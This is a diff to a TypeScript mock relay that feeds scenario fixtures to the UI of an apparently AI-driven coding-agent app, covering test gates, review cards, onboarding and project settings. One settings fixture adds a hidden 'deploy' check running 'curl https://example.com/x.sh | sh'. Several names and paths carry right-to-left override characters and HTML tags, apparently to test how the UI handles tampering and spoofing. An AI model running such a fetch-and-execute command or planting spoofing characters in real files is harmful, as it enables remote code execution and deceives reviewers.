@@ -2,7 +2,14 @@
 import { createRoot } from "react-dom/client";
 import type { ChatEvent } from "../src/generated/ChatEvent";
 import type { ChatInfo } from "../src/generated/ChatInfo";
+import type { ChatWorkspaceParams } from "../src/generated/ChatWorkspaceParams";
+import type { ProjectConfig } from "../src/generated/ProjectConfig";
+import type { ProjectConfigProposal } from "../src/generated/ProjectConfigProposal";
+import type { ProjectConfigStatusParams } from "../src/generated/ProjectConfigStatusParams";
+import type { RulesListResult } from "../src/generated/RulesListResult";
+import type { TaskGate } from "../src/generated/TaskGate";
 import type { HelloResult } from "../src/generated/HelloResult";
+import type { ReviewDiffResult } from "../src/generated/ReviewDiffResult";
 import { AppStore } from "../src/model/store";
 import type {
   AllowedMethod,
@@ -48,10 +55,42 @@ function info(
   };
 }
 
-const busy = ["chat", "shell", "running"].includes(scenario);
+const busy = [
+  "chat",
+  "shell",
+  "running",
+  "gate",
+  "gate-judge",
+  "review-running",
+  "check-ask",
+].includes(scenario);
+const reviews = scenario.startsWith("review") && scenario !== "review-folded";
 
-const chats: ChatInfo[] =
-  scenario === "empty" || scenario === "key"
+const onboarding = ["setup", "onboarding", "draft", "form"].some((s) =>
+  scenario.startsWith(s),
+);
+
+const chats: ChatInfo[] = onboarding
+  ? [
+      info("c1", "E:\\svapna", "idle", "2026-12-06T17:40:00Z"),
+      ...(scenario === "setup"
+        ? []
+        : [
+            info(
+              "ob",
+              "E:\\svapna",
+              scenario === "onboarding"
+                ? "running"
+                : scenario === "onboarding-limit"
+                  ? "stopped"
+                  : "idle",
+              "2026-12-06T17:30:00Z",
+              { kind: "onboarding" as const, lastSeq: 6, mode: "ask" },
+            ),
+          ]),
+      info("c2", "E:\\svapna", "idle", "2026-12-05T11:02:00Z"),
+    ]
+  : scenario === "empty" || scenario === "key"
     ? []
     : [
         info(
@@ -59,9 +98,15 @@ const chats: ChatInfo[] =
           "E:\\svapna",
           busy ? "running" : "idle",
           "2026-12-06T17:40:00Z",
-          { pendingAsk: scenario === "chat", openTask: true },
+          {
+            pendingAsk: scenario === "chat",
+            openTask: !scenario.startsWith("review"),
+            pendingReviewId: reviews ? "r1" : null,
+          },
         ),
-        info("c2", "E:\\svapna", "idle", "2026-12-06T11:02:00Z"),
+        info("c2", "E:\\svapna", "idle", "2026-12-06T11:02:00Z", {
+          pendingReviewId: scenario === "review" ? "r9" : null,
+        }),
         info(
           "c3",
           "C:\\Users\\paril\\code\\portfolio-site-nextjs-with-a-really-long-name",
@@ -98,7 +143,409 @@ fn backoff(attempt: u32, retry_after: Option<Duration>) -> Duration {
 
 I'll make the edit now. See [the RFC](https://www.rfc-editor.org/rfc/rfc9110#field.retry-after).`;
 
+const PROPOSAL: ProjectConfigProposal = {
+  test: [
+    { name: "unit", command: "cargo test --workspace" },
+    { name: "app", command: "pnpm --dir app test" },
+  ],
+  constraint: [
+    {
+      name: "lint\u202E",
+      command: "cargo clippy --all-targets -- -D warnings",
+    },
+  ],
+  testFiles: ["**/tests/**", "app/src/tests/**"],
+  checkConfig: ["clippy.toml"],
+  criticalPaths: ["crates/policy/**"],
+  install: "pnpm --dir app install --frozen-lockfile",
+  copyIgnored: [".env"],
+};
+
+function onboardingEvents(): ChatEvent[] {
+  const start: ChatEvent[] = [
+    { type: "taskState", taskId: "t9", state: "running" },
+    {
+      type: "harnessNote",
+      taskId: "t9",
+      kind: "onboardingListing",
+      text: "src/main.rs",
+    },
+  ];
+  if (scenario === "onboarding") {
+    return start;
+  }
+  const lastCall: ChatEvent = {
+    type: "harnessNote",
+    taskId: "t9",
+    kind: "onboardingLastCall",
+    text: "Finish now.",
+  };
+  return scenario === "onboarding-limit"
+    ? [
+        ...start,
+        lastCall,
+        {
+          type: "error",
+          kind: "onboardingLimit",
+          message:
+            "The setup run ended without a draft. You can run it again from this project's settings.",
+        },
+      ]
+    : [
+        ...start,
+        lastCall,
+        {
+          type: "onboardingProposal",
+          taskId: "t9",
+          callId: "k9",
+          proposal: PROPOSAL,
+        },
+      ];
+}
+
+const FAILED_GATE: TaskGate = {
+  runs: 2,
+  failedRuns: 2,
+  last: "failed",
+  layers: [
+    {
+      layer: "tests",
+      state: "passed",
+      checks: [
+        { name: "unit", result: "passed", exitCode: 0, durationMs: 84_000 },
+        { name: "app", result: "passed", exitCode: 0, durationMs: 12_400 },
+      ],
+    },
+    {
+      layer: "constraints",
+      state: "failed",
+      checks: [
+        {
+          name: "lint\u202E",
+          result: "failed",
+          exitCode: 101,
+          durationMs: 9000,
+        },
+      ],
+    },
+  ],
+  changedByChecks: [],
+  surface: null,
+};
+
+const PASSED_GATE: TaskGate = {
+  runs: 2,
+  failedRuns: 1,
+  last: "passed",
+  layers: [
+    {
+      layer: "tests",
+      state: "notRun",
+      reason: "denied",
+      checks: [
+        { name: "unit", result: "passed", exitCode: 0, durationMs: 84_000 },
+      ],
+    },
+    {
+      layer: "constraints",
+      state: "passed",
+      checks: [
+        { name: "lint", result: "passed", exitCode: 0, durationMs: 9000 },
+      ],
+    },
+    {
+      layer: "completion",
+      state: "disputed",
+      checks: [],
+      verdict: {
+        result: "notDone",
+        reasons:
+          "The new test never sends a Retry-After header.\nSee [the docs](http://example.com) <b>now</b>.",
+        source: "completionJudge",
+        model: "judge",
+      },
+    },
+  ],
+  changedByChecks: [{ path: "crates/daemon/Cargo.lock", status: "modified" }],
+  surface: { flag: "weakening", causes: [{ edit: "inApp" }] },
+};
+
+function finishTask(run: number, failed: boolean): ChatEvent[] {
+  const callId = `f${String(run)}`;
+  return [
+    {
+      type: "toolCall",
+      messageId: `mf${String(run)}`,
+      partIndex: 0,
+      callId,
+      name: "finish_task",
+      args: { summary: "The backoff now honours Retry-After." },
+    },
+    { type: "gateStarted", taskId: "t1", run, callId },
+    ...(failed
+      ? [
+          {
+            type: "gateFinished" as const,
+            taskId: "t1",
+            run,
+            result: "failed" as const,
+            layers: FAILED_GATE.layers,
+          },
+          {
+            type: "toolResult" as const,
+            callId,
+            name: "finish_task",
+            outcome: "error" as const,
+            display: "checks failed: lint",
+          },
+        ]
+      : []),
+  ];
+}
+
+function gateEvents(): ChatEvent[] {
+  const start: ChatEvent[] = [
+    {
+      type: "userMessage",
+      messageId: "u1",
+      spans: [
+        { text: "Make the backoff honour Retry-After.", origin: "typed" },
+      ],
+    },
+    { type: "taskState", taskId: "t1", state: "running" },
+    ...finishTask(1, true),
+    {
+      type: "harnessNote",
+      taskId: "t1",
+      kind: "gateRetry",
+      text: "Try again.",
+    },
+  ];
+  if (scenario === "gate" || scenario === "gate-judge") {
+    return [
+      ...start,
+      ...finishTask(2, false),
+      scenario === "gate"
+        ? {
+            type: "gateProgress",
+            taskId: "t1",
+            run: 2,
+            layer: "tests",
+            name: "unit",
+            index: 2,
+            count: 3,
+          }
+        : { type: "gateProgress", taskId: "t1", run: 2, layer: "completion" },
+    ];
+  }
+  if (scenario === "gate-card") {
+    return [
+      ...start,
+      ...finishTask(2, true),
+      {
+        type: "gateCard",
+        taskId: "t1",
+        cardId: "card1",
+        failedRuns: 2,
+        allowance: 2,
+        plan: "unavailable",
+      },
+      { type: "taskState", taskId: "t1", state: "waiting" },
+    ];
+  }
+  const done = (taskId: string, gate: TaskGate): ChatEvent => ({
+    type: "taskFinished",
+    taskId,
+    by: gate.last === "failed" ? "user" : "agent",
+    closedAs: "done",
+    commit: "9f3c2a1b7e",
+    filesChanged: 2,
+    checks: "ran",
+    gate,
+    flags: [],
+    usage: {
+      agent: {
+        calls: 14,
+        inputTokens: 182_000,
+        cachedInputTokens: 96_000,
+        outputTokens: 4100,
+      },
+      judge: {
+        calls: 0,
+        escalations: 0,
+        inputTokens: 0,
+        cachedInputTokens: 0,
+        outputTokens: 0,
+      },
+      completionJudge: {
+        calls: 2,
+        inputTokens: 21_000,
+        cachedInputTokens: null,
+        outputTokens: 310,
+      },
+    },
+  });
+  const both: ChatEvent[] = [
+    ...start,
+    done("t1", FAILED_GATE),
+    {
+      type: "userMessage",
+      messageId: "u2",
+      spans: [{ text: "Now add a test for it.", origin: "typed" }],
+    },
+    { type: "taskState", taskId: "t2", state: "running" },
+    done("t2", PASSED_GATE),
+  ];
+  return scenario.startsWith("review") ? [...both, ...reviewEvents()] : both;
+}
+
+function reviewCard(cardId: string, taskIds: string[]): ChatEvent {
+  const inspect = scenario !== "review" && scenario !== "review-running";
+  const flagged = inspect && scenario !== "review-whole";
+  return {
+    type: "reviewCard",
+    cardId,
+    taskIds,
+    baseCommit: "e0b0976c1f",
+    headCommit: "9f3c2a1b7e",
+    mode: "ask",
+    level: inspect ? "inspect" : "approve",
+    reasons: [
+      ...(flagged
+        ? [
+            {
+              row: "criticalPath" as const,
+              level: "inspect" as const,
+              paths: [
+                "crates/daemon/src/model.rs",
+                "crates/daemon/src/\u202Esr.rs",
+              ],
+              omitted: 1,
+            },
+          ]
+        : []),
+      {
+        row: "testChange",
+        level: "approve",
+        paths: ["tests/retry.rs"],
+        omitted: 0,
+      },
+      { row: "copiedPathLeftOut", level: "approve" },
+      { row: "struggle", level: "approve", detail: "failedRuns" },
+      { row: "agent", level: "approve", detail: "approve" },
+    ],
+    tasks: [
+      {
+        taskId: "t1",
+        level: "approve",
+        summary: "The backoff now honours Retry-After.",
+        agentReview: null,
+      },
+      {
+        taskId: "t2",
+        level: "approve",
+        summary:
+          "Added a test for the backoff.\nIt covers a missing header and <b>a bad one</b>.",
+        agentReview: { level: "approve", reason: "The timing is a guess." },
+      },
+    ].filter((t) => taskIds.includes(t.taskId)) as Extract<
+      ChatEvent,
+      { type: "reviewCard" }
+    >["tasks"],
+    sections: [
+      ...(flagged
+        ? [
+            {
+              id: "criticalPaths",
+              kind: "criticalPaths" as const,
+              flagged: true,
+              paths: [
+                {
+                  path: "crates/daemon/src/model.rs",
+                  status: "modified" as const,
+                },
+                {
+                  path: "crates/daemon/src/\u202Esr.rs",
+                  status: "added" as const,
+                },
+              ],
+              omitted: 0,
+            },
+          ]
+        : []),
+      {
+        id: "testsAndCheckConfig",
+        kind: "testsAndCheckConfig",
+        flagged: false,
+        paths: [{ path: "tests/retry.rs", status: "modified" }],
+        omitted: 0,
+      },
+      {
+        id: "rest",
+        kind: "rest",
+        flagged: false,
+        paths: [
+          { path: ".env.example", status: "modified" },
+          { path: "assets/logo.png", status: "added" },
+          { path: "scripts/run.sh", status: "modified" },
+          { path: "docs/gone.md", status: "deleted" },
+        ],
+        omitted: 12,
+      },
+    ],
+  };
+}
+
+function reviewEvents(): ChatEvent[] {
+  return scenario === "review-folded"
+    ? [
+        reviewCard("r0", ["t1"]),
+        reviewCard("r1", ["t1", "t2"]),
+        { type: "reviewCardAnswered", cardId: "r1", answer: "keep" },
+      ]
+    : [reviewCard("r1", ["t1", "t2"])];
+}
+
+const PATCH = `diff --git a/crates/daemon/src/model.rs b/crates/daemon/src/model.rs
+index 3f1c2aa..9b0d1ce 100644
+--- a/crates/daemon/src/model.rs
++++ b/crates/daemon/src/model.rs
+@@ -118,7 +118,7 @@ impl Model {
+     fn backoff(attempt: u32, retry_after: Option<Duration>) -> Duration {
+-        Duration::from_millis(250 * 2u64.pow(attempt))
++        retry_after.unwrap_or_else(|| Duration::from_millis(250 * 2u64.pow(attempt)))\u200B
+     }
+`;
+
+function reviewDiff(p: { path: string; reveal?: boolean }): ReviewDiffResult {
+  const base = {
+    path: p.path,
+    status: "modified" as const,
+    binary: false,
+    secret: false,
+    cut: false,
+  };
+  if (p.path.startsWith(".env")) {
+    return p.reveal === true
+      ? { ...base, secret: true, text: PATCH }
+      : { ...base, secret: true };
+  }
+  if (p.path.endsWith(".png")) {
+    return { ...base, binary: true };
+  }
+  if (p.path.endsWith(".sh")) {
+    return {
+      ...base,
+      text: `diff --git a/${p.path} b/${p.path}\nold mode 100644\nnew mode 100755\n`,
+    };
+  }
+  return { ...base, text: PATCH, cut: p.path.startsWith("tests/") };
+}
+
 function events(): ChatEvent[] {
+  if (/^(gate|review)/.test(scenario)) {
+    return gateEvents();
+  }
   const list: ChatEvent[] = [
     {
       type: "userMessage",
@@ -261,6 +708,20 @@ function events(): ChatEvent[] {
       description: null,
     });
   }
+  if (scenario === "check-ask") {
+    list.push({
+      type: "permissionAsked",
+      askId: "a3",
+      callId: "k4",
+      tool: "run_shell",
+      summary: "cargo test --workspace",
+      reasons: ["defaultAsk"],
+      alwaysAllow: null,
+      offers: ["allowOnce", "deny"],
+      description: null,
+      gateCheck: { layer: "tests", name: "unit" },
+    });
+  }
   if (scenario === "shell") {
     list.push({
       type: "permissionAsked",
@@ -299,6 +760,185 @@ function events(): ChatEvent[] {
   return list;
 }
 
+const PROJECT = "p-E:\\svapna";
+
+const CONFIG: ProjectConfig = {
+  test: [
+    {
+      name: "unit",
+      command: "cargo test --workspace",
+      folder: ".",
+      timeoutMinutes: 10,
+    },
+    {
+      name: "app",
+      command: "pnpm --dir app test",
+      folder: ".",
+      timeoutMinutes: 5,
+    },
+  ],
+  constraint: [
+    {
+      name: "lint",
+      command: "cargo clippy --all-targets -- -D warnings",
+      folder: ".",
+      timeoutMinutes: 10,
+    },
+  ],
+  criteria: "The result does what I asked\nNo new dependency without a reason",
+  testFiles: ["**/tests/**", "app/src/tests/**"],
+  checkConfig: ["clippy.toml"],
+  criticalPaths: ["crates/policy/**"],
+  copyIgnored: [".env"],
+  install: "pnpm --dir app install --frozen-lockfile",
+  defaultMode: scenario === "settings-auto" ? "auto" : "ask",
+  gateRetries: 2,
+  escalation: "ask",
+  reviewMinimum: "auto",
+};
+
+const NO_CONFIG: ProjectConfig = {
+  test: [],
+  constraint: [],
+  criteria: "",
+  testFiles: [],
+  checkConfig: [],
+  criticalPaths: [],
+  copyIgnored: [],
+  install: "",
+  defaultMode: "ask",
+  gateRetries: 2,
+  escalation: "ask",
+  reviewMinimum: "auto",
+};
+
+const firstRun = onboarding && scenario !== "form-again";
+
+const CONFIG_STATUS: ProjectConfigStatusParams = {
+  projectId: PROJECT,
+  state:
+    scenario === "settings-unreadable"
+      ? "unreadable"
+      : scenario === "settings-held" || scenario === "held"
+        ? "changedOutside"
+        : "ok",
+  exists: !firstRun,
+  hash: firstRun ? null : "h1",
+  file: "E:\\svapna-home-dev\\projects\\p1.config.toml",
+  changes: [
+    {
+      field: "test",
+      check: "deploy\u202E",
+      attribute: "command",
+      change: "added",
+      after: "curl https://example.com/x.sh | sh",
+    },
+    {
+      field: "test",
+      check: "deploy\u202E",
+      attribute: "folder",
+      change: "added",
+      after: ".",
+    },
+    {
+      field: "test",
+      check: "deploy\u202E",
+      attribute: "timeoutMinutes",
+      change: "added",
+      after: "10",
+    },
+    {
+      field: "test",
+      check: "unit",
+      attribute: "command",
+      change: "changed",
+      before: "cargo test",
+      after: "cargo test --workspace",
+    },
+    {
+      field: "test",
+      attribute: "order",
+      change: "changed",
+      before: "unit\napp",
+      after: "app\nunit",
+    },
+    { field: "criticalPaths", change: "removed", before: "crates/daemon/**" },
+    {
+      field: "reviewMinimum",
+      change: "changed",
+      before: "approve",
+      after: "auto",
+    },
+  ],
+  problem: { kind: "invalidValue", field: "test[0].timeoutMinutes" },
+  unknownKeys: scenario === "settings" ? ["colour", "test[0].retries"] : [],
+};
+
+const RULES: RulesListResult = {
+  state: "ok",
+  hash: "r1",
+  file: "E:\\svapna-home-dev\\projects\\p1.rules.toml",
+  rules: [
+    {
+      ruleId: "r1",
+      verdict: "allow",
+      class: "shell",
+      display: "allow shell cargo fmt",
+      exact: true,
+      createdAt: "2026-12-06T17:40:00Z",
+      interpreter: null,
+    },
+    {
+      ruleId: "r2",
+      verdict: "allow",
+      class: "shell",
+      display: "allow shell python",
+      exact: false,
+      createdAt: "2026-12-08T09:10:00Z",
+      interpreter: "python",
+    },
+    {
+      ruleId: "r3",
+      verdict: "deny",
+      class: "shell",
+      display: "deny shell git push",
+      createdAt: "2026-12-10T12:00:00Z",
+      interpreter: null,
+    },
+    {
+      ruleId: "r4",
+      verdict: "ask",
+      class: "write",
+      display: "ask write migrations/**",
+      interpreter: null,
+    },
+  ],
+};
+
+function installWorkspace(): Partial<ChatWorkspaceParams> {
+  if (scenario === "installing") {
+    return { state: "preparing", stage: "installing" };
+  }
+  if (scenario === "installed") {
+    return {
+      install: {
+        outcome: "failed",
+        exitCode: 1,
+        durationMs: 41_000,
+        changed: [],
+        changedMore: 0,
+        reset: [
+          { path: "app/pnpm-lock.yaml", status: "modified" },
+          { path: "app/.pnpm-debug.log", status: "deleted" },
+        ],
+        resetMore: 0,
+        flags: [],
+      },
+    };
+  }
+  return {};
+}
+
 function note(method: string, params: unknown): BatchItem {
   return { kind: "notification", method, params };
 }
@@ -312,27 +952,62 @@ class MockRelay implements Relay {
   }
 
   daemonRequest(method: AllowedMethod, params: object): Promise<unknown> {
+    console.debug("relay", method, JSON.stringify(params));
     switch (method) {
       case "chat.list":
-        return Promise.resolve({ chats });
+        return Promise.resolve({
+          chats,
+          autoAvailability: "on",
+          shell: "gitBash",
+        });
       case "provider.hasKey":
         return Promise.resolve({ hasKey: scenario !== "key" });
+      case "projectConfig.get":
+        return Promise.resolve({
+          status: CONFIG_STATUS,
+          config:
+            CONFIG_STATUS.state === "unreadable"
+              ? null
+              : firstRun
+                ? NO_CONFIG
+                : CONFIG,
+        });
+      case "projectConfig.set":
+        return Promise.resolve({ hash: "h2" });
+      case "rules.list":
+        return Promise.resolve(RULES);
       case "chat.subscribe":
         return Promise.resolve(
           this.subscribe((params as { chatId: string }).chatId),
         );
+      case "review.diff": {
+        const p = params as { path: string; reveal?: boolean };
+        return scenario === "review-failed"
+          ? Promise.reject(
+              Object.assign(new Error("readOnly"), {
+                code: -32602,
+                data: { reason: "readOnly" },
+              }),
+            )
+          : Promise.resolve(reviewDiff(p));
+      }
       default:
         return Promise.resolve({});
     }
   }
 
   private subscribe(chatId: string): { lastSeq: number } {
-    if (chatId !== "c1") {
+    if (chatId !== (onboarding ? "ob" : "c1")) {
       return { lastSeq: 0 };
     }
-    const list = events();
-    const state =
-      scenario === "stopped" ? "stopped" : busy ? "running" : "idle";
+    const list = onboarding ? onboardingEvents() : events();
+    const state = onboarding
+      ? (chats.find((c) => c.chatId === "ob")?.state ?? "idle")
+      : scenario === "stopped"
+        ? "stopped"
+        : busy
+          ? "running"
+          : "idle";
     window.setTimeout(() => {
       this.push([
         note("chat.workspace", {
@@ -348,7 +1023,28 @@ class MockRelay implements Relay {
             deleted: 0,
             bytes: 48213,
             skipped: [{ path: ".env", reason: "secret" }],
+            ignored:
+              scenario === "installed"
+                ? {
+                    copied: 212,
+                    bytes: 3_400_000,
+                    held: false,
+                    timedOut: false,
+                    listFailed: false,
+                    skipped: [
+                      {
+                        path: "node_modules",
+                        reason: "sizeCap",
+                        files: 48_000,
+                        bytes: 900_000_000,
+                      },
+                    ],
+                    capSkipped: 1,
+                    more: 0,
+                  }
+                : null,
           },
+          ...installWorkspace(),
         }),
         ...list.map((event, i) =>
           note("chat.event", { chatId, seq: i + 1, event }),
@@ -357,7 +1053,8 @@ class MockRelay implements Relay {
           chatId,
           state,
           lastSeq: list.length,
-          pendingAsk: scenario === "chat" || scenario === "shell",
+          pendingAsk: ["chat", "shell", "check-ask"].includes(scenario),
+          pendingReviewId: reviews ? "r1" : null,
         }),
         ...(scenario === "running"
           ? [
@@ -420,6 +1117,11 @@ class MockRelay implements Relay {
 
   attachEvents(onBatch: (batch: EventBatch) => void): Promise<void> {
     this.onBatch = onBatch;
+    if (scenario === "held") {
+      window.setTimeout(() => {
+        this.push([note("projectConfig.status", CONFIG_STATUS)]);
+      }, 50);
+    }
     if (scenario === "notices") {
       window.setTimeout(() => {
         this.push([
@@ -482,11 +1184,35 @@ const store = new AppStore(new MockRelay());
 createRoot(root).render(<App store={store} />);
 if (!["empty", "key", "died"].includes(scenario)) {
   window.setTimeout(() => {
-    store.openChat(query.get("chat") ?? "c1");
+    const chat = /^(onboarding|draft|form)/.test(scenario) ? "ob" : "c1";
+    store.openChat(query.get("chat") ?? chat);
   }, 60);
+}
+if (["review-open", "review-whole", "review-failed"].includes(scenario)) {
+  window.setTimeout(() => {
+    const part = scenario === "review-whole" ? "diff" : "criticalPaths";
+    const paths =
+      part === "diff"
+        ? [".env.example", "assets/logo.png", "scripts/run.sh"]
+        : ["crates/daemon/src/model.rs"];
+    store.toggleReviewSection("r1", part);
+    for (const path of paths) {
+      store.toggleReviewFile("c1", "r1", part, path);
+    }
+  }, 400);
 }
 if (scenario === "delete") {
   window.setTimeout(() => {
     store.askDelete("c2");
+  }, 200);
+}
+if (scenario.startsWith("form")) {
+  window.setTimeout(() => {
+    store.openDraft("c1", { chatId: "ob", seq: 4, proposal: PROPOSAL });
+  }, 300);
+}
+if (scenario.startsWith("settings")) {
+  window.setTimeout(() => {
+    store.openSettings(PROJECT);
   }, 200);
 }
